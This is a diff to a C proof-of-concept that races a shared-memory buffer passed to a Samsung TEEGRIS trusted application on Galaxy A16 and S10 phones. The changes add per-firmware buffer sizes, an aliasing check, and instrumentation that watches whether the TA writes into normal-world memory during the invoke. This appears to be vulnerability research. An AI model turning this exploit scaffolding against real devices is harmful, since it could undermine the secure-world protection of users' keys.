@@ -8,6 +8,7 @@
 #include <string.h>
 #include "tee_client_api.h"
 #include "repro.h"
+#include "zerocopy.h"
 #include <dlfcn.h>
 
 TEEC_Result (*TEEC_OpenSession_impl)(TEEC_Context*,
@@ -68,6 +69,19 @@ typedef struct pls{
     uint64_t ptr;
 }pls;
 
+/* The size the TA accepts differs per firmware: 0x212214 on the Galaxy A16,
+ * 0x212010 on the S10. Anything else is rejected with
+ * TEEC_ERROR_SHORT_BUFFER before the TA touches the buffer, so it is the first
+ * thing to vary on a new device. Override at run time:
+ * ./poc [size] [cmd] [watch_off] [watch_len]. */
+static size_t buf_size = 0x212214;
+static uint32_t cmd_id = 0x11;
+/* Watched window for the zero-copy check: small and fast so that many polls
+ * fit inside one invoke, and disjoint from the offset the racing thread writes
+ * (0x8200c), so anything seen there was written by the TA. */
+static size_t watch_off = 0x82000;
+static size_t watch_len = 12;
+
 void send_req(TEEC_Context *context, TEEC_Session *session)
 {
     cpu_set_t set;
@@ -79,8 +93,11 @@ void send_req(TEEC_Context *context, TEEC_Session *session)
     op.paramTypes = TEEC_PARAM_TYPES(TEEC_MEMREF_WHOLE, TEEC_NONE,
                                      TEEC_NONE, TEEC_NONE);
     printf("params: 0x%lx\n", op.paramTypes);
-    size_t buf_size = 0x212214; // 0x212010 for s10
     char* buf = (char*)malloc(buf_size);
+    if (buf == NULL) {
+        perror("malloc");
+        exit(-1);
+    }
     TEEC_Result res; 
     memset(buf, 0, buf_size);
   
@@ -98,6 +115,18 @@ void send_req(TEEC_Context *context, TEEC_Session *session)
     void* shm = (void*)wow2->ptr;
     printf("shm ptr %p\n", shm);
  
+    /* Is shm an alias of the client buffer, or a separate (shadow) buffer? */
+    ((volatile unsigned char *)buf)[0x1000] = 0x11;
+    ((volatile unsigned char *)shm)[0x1000] = 0x22;
+    printf("ALIAS-TEST buf=%p shm=%p  buf[0x1000]=0x%02x shm[0x1000]=0x%02x -> %s\n",
+           (void *)buf, shm,
+           ((volatile unsigned char *)buf)[0x1000],
+           ((volatile unsigned char *)shm)[0x1000],
+           ((volatile unsigned char *)buf)[0x1000] == 0x22 ? "SAME MEMORY"
+                                                           : "different buffers");
+    ((volatile unsigned char *)buf)[0x1000] = 0;
+    ((volatile unsigned char *)shm)[0x1000] = 0;
+
     op.params[0].memref.parent = &in_mem;  // the keyblock buffer
     //op.params[0].tmpref.buffer = (void*)malloc(0x1000);  // the keyblock buffer
     //op.params[0].tmpref.size =  0x1000; 
@@ -113,14 +142,33 @@ void send_req(TEEC_Context *context, TEEC_Session *session)
         perror("pthread_create failed");
         return;
     }
-    //res = TEEC_InvokeCommand_impl(session, 0x12, &op, &err_origin);
-    res = TEEC_InvokeCommand_impl(session, 0x11, &op, &err_origin);
+    /* shm is the mapping the TEE was handed, not a client-side bounce buffer,
+     * so a change here during the call is the TA writing into normal-world
+     * memory; it cannot be the client library copying results back. */
+    zc_start(shm, watch_off, watch_len);
+    res = TEEC_InvokeCommand_impl(session, cmd_id, &op, &err_origin);
+    zc_stop();
     printf("TEEC_Result: %x origin: err_origin: %x\n", res, err_origin);
 }
 
 
 int main(int argc, char **argv)
 {
+    if (argc > 1) buf_size = (size_t)strtoull(argv[1], NULL, 0);
+    if (argc > 2) cmd_id = (uint32_t)strtoul(argv[2], NULL, 0);
+    if (argc > 3) watch_off = (size_t)strtoull(argv[3], NULL, 0);
+    if (argc > 4) watch_len = (size_t)strtoull(argv[4], NULL, 0);
+    printf("buf_size 0x%zx cmd 0x%x watch 0x%zx+0x%zx\n",
+           buf_size, cmd_id, watch_off, watch_len);
+    /* The alias test writes at 0x1000 and the racing thread at 0x8200c, so
+     * the buffer must hold both, and the watched window must lie inside it. */
+    if (buf_size < 0x82010 || watch_len == 0 || watch_off > buf_size
+        || watch_len > buf_size - watch_off) {
+        fprintf(stderr, "buffer of 0x%zx bytes cannot hold offset 0x8200c "
+                "and the window 0x%zx+0x%zx\n", buf_size, watch_off, watch_len);
+        return 2;
+    }
+
     char* ta = "00000000-0000-0000-0000-5345435f4652";
     TEEC_UUID *uuid = teegris_uuid(ta); 
 
